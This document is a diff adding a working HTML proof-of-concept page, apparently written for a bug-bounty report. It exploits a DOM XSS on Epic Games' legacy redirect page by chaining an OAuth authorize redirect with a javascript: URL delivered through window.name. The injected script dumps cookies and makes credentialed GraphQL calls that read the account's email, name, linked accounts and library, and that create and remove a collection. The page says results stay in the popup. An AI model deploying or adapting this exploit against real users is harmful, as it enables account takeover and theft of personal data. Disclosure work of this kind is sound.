@@ -1,0 +1,105 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>PoC 165 escalation: DOM XSS on redirect.epicgames.com, credentialed store.epicgames.com GraphQL read and write</title>
+<h1>Finding 165 escalation: DOM XSS on redirect.epicgames.com &rarr; account PII read and write</h1>
+<p>Sign in to your own Epic account at <a href="https://store.epicgames.com/">store.epicgames.com</a> in another tab first. Then click one of the buttons. A popup opens Epic's sign-in address, which forwards to the legacy redirect notice; click "Continue to external website" there. The script then runs on redirect.epicgames.com. Results are printed in that popup only. Nothing is sent to this site.</p>
+<p><button id="read" style="font-size:22px;padding:16px">1. Read account data</button> <button id="write" style="font-size:22px;padding:16px">2. Change account data</button></p>
+<script>
+function makeLog() {
+  document.body.style.cssText = 'background:#fff;color:#000;font:15px monospace;padding:16px;margin:0';
+  document.body.textContent = '';
+  var out = [];
+  return function log(t) {
+    out.push(t);
+    var pre = document.getElementById('cors-out');
+    if (!pre) {
+      pre = document.createElement('pre');
+      pre.id = 'cors-out';
+      pre.style.cssText = 'white-space:pre-wrap;word-break:break-all;font:14px monospace;padding:12px;margin:0;background:#fff;color:#000';
+      (document.body || document.documentElement).appendChild(pre);
+    }
+    pre.textContent = out.join('\n');
+  };
+}
+function makeGql(log) {
+  return function gql(label, query, variables) {
+    return fetch('https://store.epicgames.com/graphql', {
+      method: 'POST',
+      credentials: 'include',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ query: query, variables: variables || {} })
+    }).then(function (r) {
+      return r.text().then(function (b) {
+        log('\n[' + label + '] response.type: ' + r.type + ', HTTP ' + r.status + '\n' + b);
+        return b;
+      });
+    }).catch(function (e) {
+      log('\n[' + label + '] FETCH ERROR: ' + e);
+      return '';
+    });
+  };
+}
+
+function readPayload() {
+  alert(document.domain);
+  var log = makeLog();
+  var gql = makeGql(log);
+  log('script running on: ' + location.origin);
+  log('document.cookie: ' + document.cookie);
+  var me = '';
+  gql('myAccount', 'query{Account{myAccount{country displayName email emailVerified id isLoggedIn preferredLanguage tfaEnabled lastName name minorStatus cabinedMode externalAuths{type externalAuthId}}}}')
+    .then(function (b) {
+      me = b;
+      return gql('library', 'query getUserLibrary($locale: String){Library{libraryItems(params:{includeMetadata:true}){records{catalogItemId namespace acquisitionDate catalogItem(locale:$locale){title}} responseMetadata{nextCursor}}}}', { locale: 'en' });
+    })
+    .then(function () {
+      var id = null;
+      try { id = JSON.parse(me).data.Account.myAccount.id; } catch (e) {}
+      if (id) {
+        return gql('profilePrivacy', 'query playerProfilePrivacy($epicAccountId: String!){PlayerProfile{playerProfile(epicAccountId:$epicAccountId){privacy{accessLevel} relationship}}}', { epicAccountId: id });
+      }
+      log('\nno account id (signed out), skipping profilePrivacy');
+    })
+    .then(function () { log('\ndocument.domain: ' + document.domain); });
+}
+
+function writePayload() {
+  alert(document.domain);
+  var log = makeLog();
+  var gql = makeGql(log);
+  log('script running on: ' + location.origin);
+  log('document.cookie: ' + document.cookie);
+  var LIST = 'query getCollections($accountId: String!){Library{collection{collections(accountId:$accountId){name collectionId libraryItemContentVersion}}}}';
+  var CREATE = 'mutation createCollection($accountId: String!, $name: String!){Library{collection{create(accountId:$accountId, name:$name){status data{collectionId name libraryItemContentVersion}}}}}';
+  var REMOVE = 'mutation removeCollection($accountId: String!, $collectionId: String!){Library{collection{remove(accountId:$accountId, collectionId:$collectionId){data status}}}}';
+  var cid = null;
+  gql('myAccount', 'query getAccountId{Account{myAccount{id displayName}}}')
+    .then(function (b) {
+      var accountId = null;
+      try { accountId = JSON.parse(b).data.Account.myAccount.id; } catch (e) {}
+      if (!accountId) { log('\nno account id (signed out), stopping'); return; }
+      return gql('collections before', LIST, { accountId: accountId })
+        .then(function () { return gql('createCollection', CREATE, { accountId: accountId, name: 'buggy-esc165-poc' }); })
+        .then(function (c) {
+          try { cid = JSON.parse(c).data.Library.collection.create.data.collectionId; } catch (e) {}
+          return gql('collections after create', LIST, { accountId: accountId });
+        })
+        .then(function () { if (cid) return gql('removeCollection', REMOVE, { accountId: accountId, collectionId: cid }); })
+        .then(function () { if (cid) return gql('collections after remove', LIST, { accountId: accountId }); });
+    })
+    .then(function () { log('\ndocument.domain: ' + document.domain); });
+}
+
+function build(f) {
+  return '<body><script>' + makeLog + '\n' + makeGql + '\n(' + f + ')()<\/script>';
+}
+var inner = 'https://redirect.epicgames.com/%5Blocale%5D.html?redirectTo=' + encodeURIComponent('javascript:name');
+var u = 'https://www.epicgames.com/id/authorize?client_id=864c1b1601e94b4081a2c026ec10c2d5&response_type=code&prompt=none&state=poc8661&redirect_uri=' + encodeURIComponent(inner);
+document.getElementById('read').onclick = function () {
+  window.open(u, build(readPayload));
+};
+document.getElementById('write').onclick = function () {
+  window.open(u, build(writePayload));
+};
+</script>
